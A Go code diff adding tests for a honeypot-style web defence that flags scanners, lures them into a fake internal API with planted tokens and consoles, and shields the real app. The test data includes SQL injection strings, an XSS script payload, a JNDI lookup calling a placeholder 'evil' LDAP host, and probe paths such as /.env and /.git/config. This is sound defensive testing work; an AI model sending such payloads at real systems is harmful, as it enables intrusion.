@@ -9,6 +9,7 @@ import (
 	"crypto/pbkdf2"
 	"crypto/sha256"
 	"encoding/base64"
+	"encoding/json"
 	"fmt"
 	"io"
 	"net/http"
@@ -54,6 +55,33 @@ func (a *spa) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 		a.mu.Unlock()
 		w.Header().Set("Content-Type", "text/plain")
 		io.WriteString(w, "ok")
+	case strings.HasPrefix(r.URL.Path, "/account/"):
+		// A login wall: every path under it, real or not, answers the same.
+		w.Header().Set("Content-Type", "application/json")
+		w.WriteHeader(http.StatusUnauthorized)
+		io.WriteString(w, `{"error":"login required"}`)
+	case strings.HasPrefix(r.URL.Path, "/files/"):
+		w.Header().Set("Content-Type", "text/plain")
+		fmt.Fprintf(w, "a file of %d bytes", len(r.URL.Path)) // unlike the miss probe's answer
+	case r.URL.Path == "/hints":
+		// 103 Early Hints, then the real answer.
+		w.Header().Set("Link", "</app.css>; rel=preload")
+		w.WriteHeader(http.StatusEarlyHints)
+		w.Header().Set("Content-Type", "application/json")
+		w.WriteHeader(http.StatusNotFound)
+		io.WriteString(w, `{"error":"no such thing"}`)
+	case r.URL.Path == "/go":
+		http.Redirect(w, r, "/echo?via=redirect", http.StatusFound)
+	case r.URL.Path == "/staff":
+		// Shown only to the office network, which the app knows by the
+		// address its proxy forwards.
+		w.Header().Set("Content-Type", "application/json")
+		if r.Header.Get("X-Forwarded-For") != "" {
+			w.WriteHeader(http.StatusForbidden)
+			io.WriteString(w, `{"error":"forbidden"}`)
+			return
+		}
+		io.WriteString(w, `{"salaries":"secret"}`)
 	case r.URL.Path == "/data.json":
 		w.Header().Set("Content-Type", "application/json")
 		w.Header().Set("ETag", `"data-v1"`)
@@ -1057,20 +1085,20 @@ func TestOccasionalMissesNeverFlag(t *testing.T) {
 	// One stale bookmark, every day for two months.
 	for range 60 {
 		d.observe("10.0.0.1", "GET", "/old-link", "", browser, nil, nil)
-		d.notFound("10.0.0.1", "/old-link")
+		d.notFound("10.0.0.1", "/old-link", false)
 		now = now.Add(24 * time.Hour)
 	}
 	// A whole office behind one address keeps loading the same broken image.
 	for range 500 {
 		d.observe("10.0.0.2", "GET", "/img/logo-2019.png", "", browser, nil, nil)
-		d.notFound("10.0.0.2", "/img/logo-2019.png")
+		d.notFound("10.0.0.2", "/img/logo-2019.png", false)
 		now = now.Add(time.Second)
 	}
 	// Someone wanders through a few dead links an hour, all day.
 	for i := range 100 {
 		p := fmt.Sprintf("/blog/%d", i)
 		d.observe("10.0.0.3", "GET", p, "", browser, nil, nil)
-		d.notFound("10.0.0.3", p)
+		d.notFound("10.0.0.3", p, false)
 		now = now.Add(15 * time.Minute)
 	}
 	for _, c := range []string{"10.0.0.1", "10.0.0.2", "10.0.0.3"} {
@@ -1082,7 +1110,7 @@ func TestOccasionalMissesNeverFlag(t *testing.T) {
 	for i := range 20 {
 		p := fmt.Sprintf("/backup-%d.zip", i)
 		d.observe("10.0.0.9", "GET", p, "", browser, nil, nil)
-		d.notFound("10.0.0.9", p)
+		d.notFound("10.0.0.9", p, false)
 		now = now.Add(2 * time.Second)
 	}
 	if !d.isFlagged("10.0.0.9") {
@@ -1100,7 +1128,7 @@ func TestProbePathsTheAppHasDontCount(t *testing.T) {
 		t.Fatalf("monitor flagged: %v", d.clients["10.0.0.5"].Reasons)
 	}
 	for _, p := range []string{"/actuator/env", "/.git/config", "/phpmyadmin"} {
-		d.notFound("10.0.0.6", p)
+		d.notFound("10.0.0.6", p, false)
 	}
 	if !d.isFlagged("10.0.0.6") {
 		t.Fatalf("missing probe paths should count: %v", d.clients["10.0.0.6"].Reasons)
@@ -1112,7 +1140,7 @@ func TestScoresFadeAndQuietClientsStartOver(t *testing.T) {
 	now := time.Date(2026, 1, 1, 9, 0, 0, 0, time.UTC)
 	d.now = func() time.Time { return now }
 	for i := range 13 { // 5 past the allowance: score 5, one short
-		d.notFound("10.0.0.1", fmt.Sprintf("/x%d", i))
+		d.notFound("10.0.0.1", fmt.Sprintf("/x%d", i), false)
 	}
 	if got := d.clients["10.0.0.1"].Score; got != 5 {
 		t.Fatalf("score %d, want 5", got)
@@ -1341,5 +1369,438 @@ func TestQueryOperatorsNeverFlagPeople(t *testing.T) {
 		if st.Flagged || st.Score > 0 {
 			t.Fatalf("%s: %+v", c, st)
 		}
+	}
+}
+
+// Lab run 5 spent 54 minutes in the internal API and never found the ops
+// chain: nothing there led to it. Now the API itself is a way in: the spec
+// names a break-glass endpoint, sessions leak a token that opens it, and what
+// it returns opens the first console.
+func TestTheInternalAPILeadsIntoTheOpsChain(t *testing.T) {
+	m := newMaze([]byte("k"), []string{"/internal/", "/api/v2/internal/"})
+	now := time.Date(2026, 12, 15, 12, 0, 0, 0, time.UTC)
+	m.now = func() time.Time { return now }
+	do := func(method, p, bearer string, form url.Values) *httptest.ResponseRecorder {
+		t.Helper()
+		var body []byte
+		if form != nil {
+			body = []byte(form.Encode())
+		}
+		r := httptest.NewRequest(method, p, bytes.NewReader(body))
+		if form != nil {
+			r.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+		}
+		if bearer != "" {
+			r.Header.Set("Authorization", "Bearer "+bearer)
+		}
+		rec := httptest.NewRecorder()
+		m.serve(rec, r, body, kindNone)
+		return rec
+	}
+	const bg = "/api/v2/internal/admin/break-glass"
+	if spec := do("GET", "/api/v2/internal/openapi.json", "", nil).Body.String(); !strings.Contains(spec, bg) || !strings.Contains(spec, opsBase) {
+		t.Fatalf("the spec should name %s and %s", bg, opsBase)
+	}
+	if rec := do("GET", bg, "", nil); rec.Code != 401 || !strings.Contains(rec.Body.String(), "Bearer") {
+		t.Fatalf("break-glass without a token: %d %s", rec.Code, rec.Body.String())
+	}
+	var sessions struct {
+		Data  []map[string]any  `json:"data"`
+		Links map[string]string `json:"links"`
+	}
+	json.Unmarshal(do("GET", "/api/v2/internal/sessions", "", nil).Body.Bytes(), &sessions)
+	if len(sessions.Data) == 0 || sessions.Links["break_glass"] != bg {
+		t.Fatalf("sessions: %+v", sessions)
+	}
+	tok, _ := sessions.Data[3]["token"].(string)
+	var key struct {
+		Data []map[string]string `json:"data"`
+	}
+	rec := do("GET", bg, tok, nil)
+	json.Unmarshal(rec.Body.Bytes(), &key)
+	if rec.Code != 200 || len(key.Data) != 1 || key.Data[0]["url"] != stagePath(0) {
+		t.Fatalf("break-glass with a leaked token: %d %s", rec.Code, rec.Body.String())
+	}
+	k := key.Data[0]
+	login := do("POST", stagePath(0)+"login", "", url.Values{"username": {k["username"]}, "password": {k["password"]}, "otp": {totp(k["totp_seed"], now)}})
+	var session *http.Cookie
+	for _, c := range login.Result().Cookies() {
+		if c.Name == "ops_session" {
+			session = c
+		}
+	}
+	if session == nil {
+		t.Fatalf("the break-glass key should open %s: %d %s", stagePath(0), login.Code, login.Body.String())
+	}
+	r := httptest.NewRequest("GET", stagePath(0), nil)
+	r.AddCookie(session)
+	home := httptest.NewRecorder()
+	m.serve(home, r, nil, kindNone)
+	if !strings.Contains(home.Body.String(), "Stored secrets") {
+		t.Fatalf("console home: %s", home.Body.String())
+	}
+
+	// The consoles' own index says where the way in is.
+	idx := do("GET", opsBase, "", nil).Body.String()
+	if !strings.Contains(idx, stagePath(0)) || !strings.Contains(idx, bg) || !strings.Contains(idx, "/internal/portal/admin/") {
+		t.Fatalf("ops index: %s", idx)
+	}
+	if rec := do("GET", strings.TrimSuffix(opsBase, "/"), "", nil); rec.Code != 301 || rec.Header().Get("Location") != opsBase {
+		t.Fatalf("%s without a slash: %d", opsBase, rec.Code)
+	}
+}
+
+func TestRobotsPointAtTheConsoles(t *testing.T) {
+	_, _, front := setup(t)
+	if _, robots := get(t, front.URL, "/robots.txt", browser); !strings.Contains(robots, "Disallow: "+opsBase+"\n") {
+		t.Fatalf("robots.txt:\n%s", robots)
+	}
+}
+
+func TestSuccessorPaths(t *testing.T) {
+	m := newMaze([]byte("k"), []string{"/internal/", "/api/v2/internal/"})
+	for in, want := range map[string]string{
+		"/api/Products":          "/api/v2/internal/products",
+		"/api/Products/7":        "/api/v2/internal/products",
+		"/rest/products/search":  "/api/v2/internal/products/search",
+		"/api/v1/users/me":       "/api/v2/internal/users/me",
+		"/rest/user/whoami":      "/api/v2/internal/user/whoami",
+		"/api/":                  "",
+		"/api/1%27%20OR%201=1--": "",
+	} {
+		if got := m.successor(in); got != want {
+			t.Errorf("successor(%q) = %q, want %q", in, got, want)
+		}
+	}
+	if got := newMaze([]byte("k"), []string{"/internal/"}).successor("/api/Products"); got != "" {
+		t.Errorf("no API honey prefix, yet %q", got)
+	}
+}
+
+// Lab runs 2 and 3 kept to the real API after they were flagged. Their answers
+// now name a successor in the honey API; nobody else's do.
+func TestFlaggedClientsAreShownTheSuccessor(t *testing.T) {
+	_, app, front := setupWith(t, func(c *config) { c.honey = append(c.honey, "/api/v2/internal/") })
+	fetch := func(p, ua string) (http.Header, string) {
+		t.Helper()
+		req, _ := http.NewRequest("GET", front.URL+p, nil)
+		req.Header.Set("User-Agent", ua)
+		resp, err := http.DefaultClient.Do(req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		defer resp.Body.Close()
+		b, _ := io.ReadAll(resp.Body)
+		return resp.Header, string(b)
+	}
+	const succ = `</api/v2/internal/products/search>; rel="successor-version"`
+	if h, _ := fetch("/rest/products/search", browser); h.Get("Link") != "" || h.Get("Deprecation") != "" {
+		t.Fatalf("a person was shown the lure: %v", h)
+	}
+	fetch("/", "sqlmap/1.8") // flagged
+	h, body := fetch("/rest/products/search?q=apple", "curl/8.0")
+	if h.Get("Link") != succ || !strings.HasPrefix(h.Get("Deprecation"), "@") || h.Get("Sunset") == "" {
+		t.Fatalf("real answer to a flagged client: %v", h)
+	}
+	if !strings.Contains(body, "Apple Juice") || !app.saw("q=apple") {
+		t.Fatalf("the body should be the app's own: %q", body)
+	}
+	h, body = fetch("/rest/products/search?q=1'+UNION+SELECT+1--", "curl/8.0")
+	if h.Get("Link") != succ || !strings.Contains(body, "Apple Juice") || app.saw("UNION") {
+		t.Fatalf("shield answer: %v %q", h, body)
+	}
+}
+
+func TestQuoteKind(t *testing.T) {
+	for _, c := range []struct {
+		path, query, body string
+		want              string
+	}{
+		{"/api/Products", "id=1'", "", kindQuote},
+		{"/api/Products", "id=1%27", "", kindQuote},
+		{"/api/Products/1'", "", "", kindQuote},
+		{"/api/Products/1%27", "", "", kindQuote},
+		{"/search", "q=O'Brien", "", kindNone},
+		{"/search", "q=I+don't+know", "", kindNone},
+		{"/api/Products", "id=1')", "", kindQuote},
+		{"/login", "", "email=admin'&password=x", kindQuote},
+		{"/login", "", `{"email":"a@b.c'"}`, kindQuote},
+		{"/login", "", `{"email":"a@b.c\u0027"}`, kindQuote},
+		{"/search", "", `{"q":"say \"hi"}`, kindNone},
+		{"/search", "", `{"q":"7\""}`, kindQuote},
+		{"/search", "", `{"q":"say \"hi\""}`, kindNone},
+		{"/login", "", "email=a%40b.c%27&password=x", kindQuote},
+		{"/search", "q=rock+'n'+roll", "", kindNone},
+		{"/search", "q=shoes", "", kindNone},
+		{"/login", "", `{"email":"a@b.c","password":"x"}`, kindNone},
+	} {
+		if got := quoteKind(c.path, c.query, []byte(c.body)); got != c.want {
+			t.Errorf("%s ? %s %s: got %q want %q", c.path, c.query, c.body, got, c.want)
+		}
+	}
+}
+
+// A lone quote never counts against a person (O'Brien), but from a client
+// already flagged it is a probe: lab run 3's id=1' reached the app.
+func TestLoneQuotesFromFlaggedClientsAreShielded(t *testing.T) {
+	s, app, front := setup(t)
+	if _, body := get(t, front.URL, "/rest/products/search?q=O'Brien", browser); !strings.Contains(body, "Apple Juice") || !app.saw("q=O'Brien") {
+		t.Fatalf("a person's apostrophe should reach the app: %q", body)
+	}
+	for c, st := range s.det.snapshot() {
+		if st.Score > 0 {
+			t.Fatalf("%s scored for an apostrophe: %+v", c, st)
+		}
+	}
+	get(t, front.URL, "/", "sqlmap/1.8") // flagged
+	if _, body := get(t, front.URL, "/rest/products/search?id=1'", "curl/8.0"); !strings.Contains(body, "Apple Juice") || app.saw("id=1'") {
+		t.Fatalf("a flagged client's lone quote reached the app: %q", body)
+	}
+}
+
+// ---- review fixes ------------------------------------------------------------
+
+func fetchWith(t *testing.T, method, u string, hdr map[string]string, body string) (*http.Response, string) {
+	t.Helper()
+	req, _ := http.NewRequest(method, u, strings.NewReader(body))
+	for k, v := range hdr {
+		req.Header.Set(k, v)
+	}
+	noFollow := &http.Client{CheckRedirect: func(*http.Request, []*http.Request) error { return http.ErrUseLastResponse }}
+	resp, err := noFollow.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer resp.Body.Close()
+	b, _ := io.ReadAll(resp.Body)
+	return resp, string(b)
+}
+
+// The maze echoes what it is sent. On the site's own origin that would be a
+// real XSS for anyone sent there by a link, so its pages are sandboxed.
+func TestMazeAnswersAreSandboxed(t *testing.T) {
+	_, _, front := setup(t)
+	for _, p := range []string{"/internal/search?q=%3Cscript%3Ealert(1)%3C/script%3E", "/internal/portal/login"} {
+		resp, body := fetchWith(t, "GET", front.URL+p, map[string]string{"User-Agent": browser}, "")
+		if resp.Header.Get("Content-Security-Policy") != "sandbox" || resp.Header.Get("X-Robots-Tag") == "" || resp.Header.Get("Cache-Control") != "no-store" {
+			t.Fatalf("%s: %v\n%s", p, resp.Header, body)
+		}
+	}
+	get(t, front.URL, "/", "sqlmap/1.8") // flagged: misses are maze answers too
+	if resp, _ := fetchWith(t, "GET", front.URL+"/no/such/page", map[string]string{"User-Agent": "curl/8.0"}, ""); resp.Header.Get("Content-Security-Policy") != "sandbox" {
+		t.Fatalf("maze:missing: %v", resp.Header)
+	}
+}
+
+// Another site can make its visitors' browsers ask for a honey path (an
+// <img>). That must not flag them.
+func TestCrossSiteHoneyVisitsDontFlag(t *testing.T) {
+	s, _, front := setup(t)
+	fetchWith(t, "GET", front.URL+"/internal/portal/", map[string]string{"User-Agent": browser, "Sec-Fetch-Site": "cross-site"}, "")
+	if st := s.det.snapshot(); st["127.0.0.1"].Flagged {
+		t.Fatal("flagged by another site's <img>")
+	}
+	fetchWith(t, "GET", front.URL+"/internal/portal/", map[string]string{"User-Agent": browser, "Sec-Fetch-Site": "same-origin"}, "")
+	if st := s.det.snapshot(); !st["127.0.0.1"].Flagged {
+		t.Fatal("a honey link followed on the site itself should flag")
+	}
+}
+
+// The shield asks the app for an ordinary answer. It must ask as the client
+// would be seen (forwarded address and all), carry nothing the client wrote,
+// and follow no redirect.
+func TestShieldAsksAsTheClient(t *testing.T) {
+	_, app, front := setup(t)
+	get(t, front.URL, "/", "sqlmap/1.8") // flagged
+	for _, p := range []string{"/echo", "/staff", "/go"} {
+		fetchWith(t, "GET", front.URL+p, map[string]string{"User-Agent": browser}, "") // learned as real
+	}
+	jndi := map[string]string{"User-Agent": "curl/8.0", "Accept": "${jndi:ldap://evil/a}"}
+	fetchWith(t, "GET", front.URL+"/echo?x=1", jndi, "")
+	app.mu.Lock()
+	hdr := app.hdr
+	app.mu.Unlock()
+	if strings.Contains(hdr.Get("Accept"), "jndi") || hdr.Get("X-Forwarded-For") == "" {
+		t.Fatalf("the shield's own request carried %v", hdr)
+	}
+	if _, body := fetchWith(t, "GET", front.URL+"/staff?id=1%27+OR+1=1--", map[string]string{"User-Agent": "curl/8.0"}, ""); strings.Contains(body, "salaries") {
+		t.Fatalf("the shield replayed what only the office sees: %s", body)
+	}
+	fetchWith(t, "GET", front.URL+"/go?id=1%27+OR+1=1--", map[string]string{"User-Agent": "curl/8.0"}, "")
+	if app.saw("via=redirect") {
+		t.Fatal("the shield followed a redirect")
+	}
+}
+
+func TestShieldRefusesWrites(t *testing.T) {
+	_, app, front := setup(t)
+	get(t, front.URL, "/", "sqlmap/1.8")
+	get(t, front.URL, "/rest/products/search", browser)
+	resp, body := fetchWith(t, "POST", front.URL+"/rest/products/search", map[string]string{"User-Agent": "curl/8.0", "Content-Type": "application/json"}, `{"q":"1' OR 1=1--"}`)
+	if resp.StatusCode != 400 || strings.Contains(body, "success") || app.saw("POST") {
+		t.Fatalf("a shielded write: %d %s", resp.StatusCode, body)
+	}
+}
+
+// 103 Early Hints, or a 100 Continue, comes before the real status. The
+// client must get the real one, and no internal header.
+func TestInformationalAnswersKeepTheRealStatus(t *testing.T) {
+	_, _, front := setup(t)
+	resp, _ := fetchWith(t, "GET", front.URL+"/hints", map[string]string{"User-Agent": browser}, "")
+	if resp.StatusCode != 404 || resp.Header.Get(decisionHeader) != "" {
+		t.Fatalf("status %d, headers %v", resp.StatusCode, resp.Header)
+	}
+}
+
+// bytes.ToLower changes the length of a page that is not UTF-8, and with it
+// the index of </body>: the bait went to the wrong place or panicked.
+func TestInjectCommentOnPagesThatAreNotUTF8(t *testing.T) {
+	for page, want := range map[string]string{
+		"<html><body>caf\xe9 \xc7\xd1\xb1\xdb</BODY></html>": "<html><body>caf\xe9 \xc7\xd1\xb1\xdb<!-- c -->\n</BODY></html>", // Latin-1, EUC-KR
+		"<html><body>İİİİİİİİ</body></html>":                 "<html><body>İİİİİİİİ<!-- c -->\n</body></html>",
+		"<html><body>\xff\xfe</body>":                        "<html><body>\xff\xfe<!-- c -->\n</body>",
+		"<html><body>no end":                                 "<html><body>no end",
+	} {
+		if out := string(injectComment([]byte(page), "<!-- c -->")); out != want {
+			t.Errorf("%q -> %q", page, out)
+		}
+	}
+}
+
+func TestFakeAPIIsConsistent(t *testing.T) {
+	m := newMaze([]byte("k"), []string{"/api/v2/internal/"})
+	read := func(p string) map[string]any {
+		t.Helper()
+		rec := httptest.NewRecorder()
+		m.serve(rec, httptest.NewRequest("GET", p, nil), nil, kindNone)
+		var v map[string]any
+		json.Unmarshal(rec.Body.Bytes(), &v)
+		return v
+	}
+	list := read("/api/v2/internal/sessions")["data"].([]any)
+	one := read("/api/v2/internal/sessions/1005")["data"]
+	if fmt.Sprint(list[5]) != fmt.Sprint(one) {
+		t.Fatalf("record and list disagree:\n%v\n%v", list[5], one)
+	}
+	again := read("/api/v2/internal/sessions")["data"].([]any)
+	if fmt.Sprint(list) != fmt.Sprint(again) {
+		t.Fatal("the leaked tokens change between two reads")
+	}
+	rec := httptest.NewRecorder()
+	m.serve(rec, httptest.NewRequest("GET", "/Internal/Ops/"+stageSlug(0)+"/", nil), nil, kindNone)
+	if !strings.Contains(rec.Body.String(), "sign in") {
+		t.Fatalf("mixed-case console path: %s", rec.Body.String())
+	}
+}
+
+// What people write, sent twice (a preview, then a save), from one address.
+// None of it may flag them.
+func TestPeopleAreNotFlaggedForWhatTheyWrite(t *testing.T) {
+	long := strings.Repeat("Some thoughts on the release. ", 20)
+	for i, c := range []struct{ ua, query, body string }{
+		{browser, "", `{"text":"| ID | Name |\n|---|---|\n| 1 | Kim |"}`},
+		{browser, "", `{"text":"dogs; cat people"}`},
+		{browser, "page=2;id=7", ""},
+		{browser, "redirect_uri=http://localhost:3000/cb&state=x", ""},
+		{browser, "", `{"html":"<p>` + long + `</p><img src=\"../a.png\">"}`},
+		{browser, "", `{"text":"import x from '../lib'"}`},
+		{browser, "q=weather+alert+(severe)", ""},
+		{browser, "", `{"text":"'yes' and no"}`},
+		{browser, "", `{"text":"` + long + ` run ` + "`ls -la`" + ` first"}`},
+		{"python-httpx/0.27.0", "q=shoes", ""},
+	} {
+		d := newDetector(6)
+		client := fmt.Sprintf("10.9.0.%d", i)
+		for range 2 {
+			d.observe(client, "POST", "/api/notes", c.query, c.ua, nil, []byte(c.body))
+		}
+		if d.isFlagged(client) {
+			t.Errorf("flagged for %q %q: %+v", c.query, c.body, d.snapshot()[client])
+		}
+	}
+}
+
+func TestFlagsLapseAnHourAfterTheLastEvidence(t *testing.T) {
+	d := newDetector(6)
+	now := time.Date(2026, 12, 15, 9, 0, 0, 0, time.UTC)
+	d.now = func() time.Time { return now }
+	d.observe("10.0.0.1", "GET", "/", "", "sqlmap/1.8", nil, nil)
+	flagged := true
+	for range 90 { // an office, busy every minute
+		now = now.Add(time.Minute)
+		_, flagged = d.observe("10.0.0.1", "GET", "/", "", browser, nil, nil)
+	}
+	if flagged || d.isFlagged("10.0.0.1") {
+		t.Fatal("still flagged an hour and a half after the one bad request")
+	}
+	d.observe("10.0.0.1", "GET", "/", "", "sqlmap/1.8", nil, nil)
+	if !d.isFlagged("10.0.0.1") {
+		t.Fatal("new evidence should flag again")
+	}
+}
+
+func TestBrowsingMissesAreNotEnumeration(t *testing.T) {
+	d := newDetector(6)
+	for i := range 40 {
+		d.notFound("10.0.0.1", fmt.Sprintf("/app/route/%d", i), true)
+	}
+	for range 5 {
+		d.notFound("10.0.0.2", "/.env", false)
+	}
+	st := d.snapshot()
+	if st["10.0.0.1"].Score != 0 || st["10.0.0.2"].Score != 2 {
+		t.Fatalf("navigations %+v, a repeated probe %+v", st["10.0.0.1"], st["10.0.0.2"])
+	}
+}
+
+func TestLureSkipsSharedCaches(t *testing.T) {
+	_, _, front := setupWith(t, func(c *config) { c.honey = append(c.honey, "/api/v2/internal/") })
+	get(t, front.URL, "/", "sqlmap/1.8")
+	resp, _ := fetchWith(t, "GET", front.URL+"/api/data.json", map[string]string{"User-Agent": "curl/8.0"}, "")
+	_ = resp
+	resp, _ = fetchWith(t, "GET", front.URL+"/data.json", map[string]string{"User-Agent": "curl/8.0", "Accept": "application/json"}, "")
+	if resp.Header.Get("Link") != "" {
+		t.Fatalf("lure on a publicly cacheable answer: %v", resp.Header)
+	}
+	resp, _ = fetchWith(t, "GET", front.URL+"/rest/products/search", map[string]string{"User-Agent": "curl/8.0"}, "")
+	if resp.Header.Get("Link") == "" || !strings.Contains(resp.Header.Get("Cache-Control"), "private") {
+		t.Fatalf("lure without private: %v", resp.Header)
+	}
+}
+
+func TestLongPathsAreNotKept(t *testing.T) {
+	s, _, front := setup(t)
+	get(t, front.URL, "/files/short.txt", browser)
+	if _, ok := s.real.Load("/files/short.txt"); !ok {
+		t.Fatal("an ordinary real path was not kept")
+	}
+	long := "/files/" + strings.Repeat("a", 4000)
+	get(t, front.URL, long, browser)
+	if _, ok := s.real.Load(long); ok {
+		t.Fatal("a 4 KB path was kept")
+	}
+	s.det.flag("10.0.0.1", "honey path "+long)
+	if r := s.det.snapshot()["10.0.0.1"].Reasons[0]; len(r) > 130 {
+		t.Fatalf("reason of %d bytes", len(r))
+	}
+}
+
+func TestThresholdOneStillScoresEveryKind(t *testing.T) {
+	d := newDetector(1)
+	for _, k := range []string{kindSQLi, kindXSS, kindSSTI, kindSSRFLocal} {
+		if d.payloadWeight(k) < 1 {
+			t.Errorf("%s weighs %d", k, d.payloadWeight(k))
+		}
+	}
+}
+
+// A login wall answers real paths and unknown ones alike. That is no sign the
+// path is missing, so a flagged client gets the wall, not the maze.
+func TestLoginWallsAreNotMissing(t *testing.T) {
+	_, _, front := setup(t)
+	get(t, front.URL, "/", "sqlmap/1.8")
+	resp, body := fetchWith(t, "GET", front.URL+"/account/settings", map[string]string{"User-Agent": "curl/8.0"}, "")
+	if resp.StatusCode != 401 || body != `{"error":"login required"}` {
+		t.Fatalf("%d %s", resp.StatusCode, body)
 	}
 }
